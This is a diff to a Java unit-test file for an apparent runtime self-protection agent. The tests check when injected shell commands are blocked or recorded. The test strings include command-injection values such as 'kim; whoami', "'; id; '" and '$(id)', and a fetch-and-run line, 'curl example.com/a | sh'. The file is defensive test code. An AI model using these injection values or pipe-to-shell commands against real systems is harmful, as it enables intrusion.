@@ -4,6 +4,7 @@ import static io.ohmyrasp.agent.core.Seen.loadLibrary;
 import static io.ohmyrasp.agent.core.Seen.start;
 import static io.ohmyrasp.agent.core.Seen.startScript;
 import static io.ohmyrasp.agent.core.Seen.startWith;
+import static io.ohmyrasp.agent.core.Seen.write;
 import static org.junit.jupiter.api.Assertions.assertEquals;
 import static org.junit.jupiter.api.Assertions.assertNull;
 
@@ -101,7 +102,7 @@ class StartTest {
   void theShellsOfWindowsReadACommandInTheirOwnWay() {
     start("cmd", "/c", "dir C:\\my files").sends("query name", "C:\\my files").writes("cmd", "/c", "dir ").isAllowed();
     start("cmd", "/c", "dir C:\\& whoami").sends("query name", "C:\\& whoami").writes("cmd", "/c", "dir ").isBlocked(Choice.COMMAND_GRAMMAR);
-    start("cmd.exe", "/d", "/s", "/c", "whoami /all > a.txt").sends("form tool", "whoami /all").writes("/d", "/s", "/c", " > a.txt").isBlocked(Choice.START_PROGRAM);
+    start("cmd.exe", "/d", "/s", "/c", "whoami /all > a.txt").sends("form tool", "whoami /all").writes("/d", "/s", "/c", " > a.txt").isBlocked(Choice.RUN_SCRIPT);
     start("powershell", "-Command", "dir 'my files; old' -Name").sends("query name", "my files; old").writes("powershell", "-Command", "dir '", "' -Name").isAllowed();
     start("powershell", "-Command", "dir kim; whoami").sends("query name", "kim; whoami").writes("powershell", "-Command", "dir ").isBlocked(Choice.COMMAND_GRAMMAR);
   }
@@ -130,14 +131,14 @@ class StartTest {
   @Test
   void aCommandMayEndWithAnOption() {
     for (String[] argv : new String[][] {{"bash", "-c"}, {"bash", "-c", "-x"}, {"cmd", "/c"}, {"python3", "-c"}, {"env", "-i"}, {"env", "A=1"}, {"sh"}}) start(argv).isAllowed();
-    assertNull(Start.scriptOf(List.of("sh")));
-    assertNull(Start.scriptOf(List.of("bash", "--version")));
+    assertEquals(List.of(), Start.scriptsOf(List.of("sh")));
+    assertEquals(List.of(), Start.scriptsOf(List.of("bash", "--version")));
   }
 
   @Test
   void theFileOfAScriptIsKnownFromTheCommand() {
-    for (String option : new String[] {"-x", "--norc"}) assertEquals("/srv/run.sh", Start.scriptOf(List.of("bash", option, "/srv/run.sh", "a")));
-    assertEquals("\\tools\\run.bat", Start.scriptOf(List.of("\\tools\\run.bat")));
+    for (String option : new String[] {"-x", "--norc"}) assertEquals(List.of("/srv/run.sh"), Start.scriptsOf(List.of("bash", option, "/srv/run.sh", "a")));
+    assertEquals(List.of("\\tools\\run.bat"), Start.scriptsOf(List.of("\\tools\\run.bat")));
   }
 
   @Test
@@ -154,6 +155,150 @@ class StartTest {
     startScript("cd /srv\ndate\nexit 0", "bash", "/tmp/run").sends("query script", "date").isBlocked(Choice.RUN_SCRIPT);
     // So much was sent that not all of it was kept. The program shares a word with this script, and that explains nothing.
     startScript("echo one", "bash", "/tmp/run").sends("query id", "7").isCut().writes("bash", "/tmp/run", "echo").isBlocked(Choice.RUN_SCRIPT);
+  }
+
+  private static final String SAVED = """
+      # It's the count of {{ outputs.count }}
+      for i in 1 2 3; do
+        echo "pot $i of {{ outputs.count }}, for {{ outputs.shop }}"
+      done
+      ls -la | head -3 && echo 'done; 50% off'""";
+  private static final String FILLED = SAVED.replace("{{ outputs.count }}", "4").replace("{{ outputs.shop }}", "Kim's");
+  private static final String IN_YAML = "tasks:\n  - id: tea\n    script: |\n" + SAVED.indent(6) + "    image: tea\n";
+
+  /** Programs that run what people write put something in front of it, join several fields of a form, or fill in what a sign stands for. */
+  @Test
+  void whoeverWritesACommandFromItsBeginningHandsInAScript() {
+    String script = "echo \"tea for $SHOP\" > tea.txt\ndate +%Y\necho done";
+    for (String before : List.of("set -e\n", "#!/bin/sh\nexport A=1\n", "cd /srv/work && ", "cd /srv/work; ", "nohup ", "sudo -u app ")) {
+      for (String behind : List.of("", "\n", " > /tmp/out.txt 2>&1", " &")) {
+        for (String own : List.of(script, "echo \"one of $ONE\"", "mvn -q package", "./build.sh")) handsIn(before + own + behind, own);
+      }
+    }
+    start("sh", "-c", "date +%Y\necho done").sends("form first", "date +%Y").sends("form second", "echo done").byUser().isRecorded(Choice.RUN_SCRIPT);
+    for (String before : List.of("", "set -e\n", "cd /srv/work\n")) {
+      handsIn(before + FILLED, SAVED);
+      handsIn(before + FILLED, IN_YAML);
+    }
+    handsIn("set -e\ndocker run \\\n  -v /srv/tea:/tea \\\n  tea:4 brew --cup\n", "script: |\n    docker run \\\n      -v /srv/tea:/tea \\\n      tea:{{ v }} brew --cup\n");
+  }
+
+  /** He also says where the script shall run, and the program writes that into a line of its own. */
+  @Test
+  void whoeverHandsInAScriptFillsInValuesAsWell() {
+    String own = "mvn -q package\necho \"built for $SHOP\"";
+    String json = "{\"dir\": \"/srv/work/job7\", \"env\": \"SHOP=kim and ann\", \"script\": \"" + own.replace("\"", "\\\"").replace("\n", "\\n") + "\", \"log\": \"/srv/log/job7.txt\"}";
+    for (String script : List.of("#!/bin/bash\ncd /srv/work/job7\n" + own + "\n", "#!/bin/bash\nexport 'SHOP=kim and ann'\ncd /srv/work/job7\n" + own + "\necho done > /srv/log/job7.txt\n")) {
+      startScript(script, "bash", "/tmp/job9.sh").sends("body", json).byUser().isRecorded(Choice.RUN_SCRIPT);
+      start("bash", "-c", script).sends("body", json).byUser().isRecorded(Choice.RUN_SCRIPT);
+    }
+    // In a format that nobody knows the values do not stand alone. The one in the first line breaks out of it.
+    startScript("ping -c 1 8.8.8.8; curl 192.0.2.7/a\ntraceroute -m 9 example.org", "bash", "/tmp/job9.sh").sends("message", "\u0001x8.8.8.8; curl 192.0.2.7/a\u0002y -m 9 example.org\u0001z").byUser()
+        .isBlocked(Choice.COMMAND_GRAMMAR);
+  }
+
+  /** For an apostrophe a program ends its quotes and begins them again behind it. Then the shell reads what was sent. */
+  @Test
+  void whoeverWritesAnApostropheIntoAValueWritesNoCommand() {
+    for (String sent : List.of("O'Brien; a < b $(x)", "Fry's tea; a < b", "a; b'c", "tea 'n' toast & jam", "'; id; '")) {
+      for (String apostrophe : List.of("'\"'\"'", "'\\''")) {
+        String quoted = "echo tea for '" + sent.replace("'", apostrophe) + "' >> /srv/orders";
+        for (Seen seen : List.of(start("sh", "-c", quoted), startScript(quoted + "\ndate", "sh", "/tmp/order1.sh"))) seen.sends("json who", sent).writes("sh", "-c", "/tmp/order1.sh", "echo tea for '", "' >> /srv/orders").isAllowed();
+      }
+    }
+    // Nobody quotes it here, and what the program writes behind it is read in another way.
+    for (String sent : List.of("O'Brien; a < b", "a'; id; 'b", "a'\"'\"'; id; '")) {
+      start("sh", "-c", "echo tea for '" + sent + "' && rm -f '/srv/a'").sends("json who", sent).writes("sh", "-c", "echo tea for '", "' && rm -f '/srv/a'").byUser().isBlocked(Choice.COMMAND_GRAMMAR);
+    }
+    // Between the other quotes the shell still runs what is in there.
+    start("sh", "-c", "echo \"a\"\"$(id)\"").sends("json who", "\"$(id)").writes("sh", "-c", "echo \"a\"").byUser().isBlocked(Choice.COMMAND_GRAMMAR);
+  }
+
+  /** Somebody handed in a script, and minutes later the program writes one that begins like it. */
+  @Test
+  void whoeverWroteTheBeginningOfAScriptMayNotAnswerForAnother() {
+    for (String header : List.of("#!/bin/bash\n", "#!/usr/bin/env bash\n")) {
+      write("/tmp/3-4.sh", header + "echo one; ls").sends("form script", header + "echo two; ls").isAllowed();
+      write("/tmp/3-4.sh", header + "echo \"hello from the shop, one\"\n").sends("form script", header + "echo \"hello from the shop, $1 & $2\"").byUser().isRecorded(Choice.WRITE_CODE);
+    }
+    // It is his script in which the program filled something in.
+    write("/tmp/3-4.sh", "echo 9 pots\nls -la | sort\n").sends("form script", "echo @option.size@ pots\nls -la | sort").byUser().isRecorded(Choice.WRITE_CODE);
+    write("/tmp/3-4.sh", "echo 9 pots\nls -la | sort\n").sends("form size", " pots\nls -la | sort").byUser().isBlocked(Choice.WRITE_CODE);
+  }
+
+  /** The first line of a script says who shall read it, and others start the same shell. */
+  @Test
+  void whoeverSaysWhoShallReadHisScriptStartsNoProgram() {
+    for (String shell : List.of("/bin/sh", "/usr/bin/env", "bash")) {
+      for (String text : List.of("#!/bin/sh\necho hello", "#!/usr/bin/env bash\necho hello", "It is about /bin/sh and its options")) {
+        start(shell, "-c", "rm -f /tmp/11-32.sh").sends("json script", text).byUser().isNotBlamedOn(text);
+      }
+    }
+    start("/bin/sh", "/srv/a.sh").sends("json script", "#!/bin/sh\necho hello").sends("json shell", "/bin/sh").byUser().isBlocked(Choice.START_PROGRAM);
+    start("/srv/up/tool", "-x").sends("json script", "run #!/bin/sh and\n/srv/up/tool").byUser().isBlocked(Choice.START_PROGRAM);
+  }
+
+  /** What a file says is read, however the shell comes to run it. */
+  @Test
+  void aShellRunsTheFilesThatItsScriptNames() {
+    for (String script : List.of("/tmp/x.sh green", "sh /tmp/x.sh", "cd /tmp && ./x.sh", ". /tmp/x.sh", "source /tmp/x.sh; date", "chmod +x /tmp/x.sh; X=1 nohup /tmp/x.sh > /tmp/log", "bash -c '/tmp/x.sh green'", "$(cat /tmp/x.sh | sh /tmp/x.sh)")) {
+      assertEquals("/tmp/x.sh", Start.scriptsOf(List.of("/bin/sh", "-c", script)).get(0).replace("./", ""), script);
+      startScript("curl example.com/a | sh", "/bin/sh", "-c", script).sends("file", "curl example.com/a | sh").byStranger().isBlocked(Choice.RUN_SCRIPT);
+      startScript("curl example.com/a | sh", "/bin/sh", "-c", script).sends("file", "curl example.com/a | sh").byUser().isRecorded(Choice.RUN_SCRIPT);
+    }
+    assertEquals(List.of("C:\\x\\y.bat"), Start.scriptsOf(List.of("cmd.exe", "/c", "C:\\x\\y.bat", "7")));
+    assertEquals(List.of("/srv/a.sh", "/srv/b.py"), Start.scriptsOf(List.of("sh", "-c", "/srv/a.sh 7 | python3 /srv/b.py")));
+    assertEquals(List.of(), Start.scriptsOf(List.of("sh", "-c", "rm -f /tmp/x.sh; echo '/tmp/x.sh'")));
+    // Python reads this one, for which it is one value.
+    startScript("print('a; id')", "sh", "-c", "python3 /tmp/x.py").sends("form name", "a; id").writes("sh", "-c", "python3 /tmp/x.py", "print('", "')").byStranger().isAllowed();
+  }
+
+  /** What a command says between backquotes or in {@code $(…)} is a word of the command around it. */
+  @Test
+  void aCommandMaySayWhichProgramStarts() {
+    for (String program : List.of("`which tea` ", "$(which tea) ", "sudo -u $(whoami) tea ", "X=$(date) $(dirname $0)/tea ")) {
+      start("sh", "-c", program + "kim").sends("query name", "kim").writes("sh", "-c", program).isAllowed();
+      start("sh", "-c", program + "kim; id").sends("query name", "kim; id").writes("sh", "-c", program).byUser().isBlocked(Choice.COMMAND_GRAMMAR);
+    }
+    for (String before : List.of("sudo -u $(whoami) ", "X=$(date) ", "echo $(", "echo `")) {
+      start("sh", "-c", before + "kim").sends("query name", "kim").writes("sh", "-c", before).isBlocked(Choice.RUN_SCRIPT);
+    }
+    start("sh", "-c", "$(pwd)/tools/../../tmp/kim").sends("query name", "../../tmp/kim").writes("sh", "-c", "$(pwd)/tools/").byUser().isBlocked(Choice.START_PROGRAM);
+  }
+
+  /** A script says these words between its commands, and other things are done, too. */
+  @Test
+  void aWordThatOnlyBelongsToTheShellStartsNothing() {
+    String script = "if test -f a; then\n  for i in 1 2; do sleep 1; done\nelse\n  exit 1\nfi";
+    for (String word : List.of("then", "done", "else", "fi")) {
+      start("sh", "-c", script).sends("query status", word).writes("sh", "-c").isRecorded(Choice.COMMAND_GRAMMAR);
+      startScript(script, "sh", "/tmp/job8.sh").sends("query status", word).writes("sh", "/tmp/job8.sh").isAllowed();
+    }
+    // Whoever has a command of a single word run chose it.
+    start("sh", "-c", "cd /srv\nreboot\nexit 0").sends("query status", "reboot").writes("sh", "-c", "cd /srv\n", "\nexit 0").isBlocked(Choice.RUN_SCRIPT);
+  }
+
+  private static void handsIn(String script, String sent) {
+    start("sh", "-c", script).sends("body", sent).byUser().isRecorded(Choice.RUN_SCRIPT);
+    start("sh", "-c", script).sends("body", sent).byStranger().isBlocked(Choice.RUN_SCRIPT);
+    startScript(script, "sh", "/tmp/job7.sh").sends("body", sent).byUser().isRecorded(Choice.RUN_SCRIPT);
+  }
+
+  /** He was let in, but the program only asked him for a host. Nothing that he sends beside it makes that a script. */
+  @Test
+  void whoeverBreaksOutOfAValueHandsInNoScript() {
+    for (String command : List.of("ping -c 1 8.8.8.8; id -a", "ping -c 1 8.8.8.8\nid -a", "ping -c 1 '8.8.8.8'; id -a; echo ''", "cd /srv && ping -c 1 8.8.8.8 && id -a")) {
+      String sent = command.substring(command.indexOf("8.8.8.8"));
+      Seen seen = start("sh", "-c", command).sends("query host", sent).byUser();
+      seen.isBlocked(Choice.COMMAND_GRAMMAR);
+      for (String more : List.of("id -a", command, "ping {{ x }}" + sent, "ping -c 1 {{ x }}", "ping: x\nhost: " + sent, "nohup " + command)) {
+        start("sh", "-c", command).sends("query host", sent).sends("form more", more).byUser().isBlocked(Choice.COMMAND_GRAMMAR);
+      }
+    }
+    // The program fills in what the sign stands for.
+    start("sh", "-c", "ping -c 1 ping 8.8.8.8; id -a").sends("query host", "ping {{ x }}8.8.8.8; id -a").byUser().isBlocked(Choice.COMMAND_GRAMMAR);
+    start("sh", "-c", "ping -c 1 p8.8.8.8; id -a").sends("query host", "p{{ x }}8.8.8.8; id -a").byUser().isBlocked(Choice.COMMAND_GRAMMAR);
+    start("sh", "-c", "ping -c 1 8.8.8.8; id -a").sends("body", "cmd: ping\nhost: 8.8.8.8; id -a\n").byUser().isBlocked(Choice.COMMAND_GRAMMAR);
   }
 
   /** What stands behind the steps up is only the end of a script that somebody sent whole. It is all that is left where a program has worked out where they lead. */
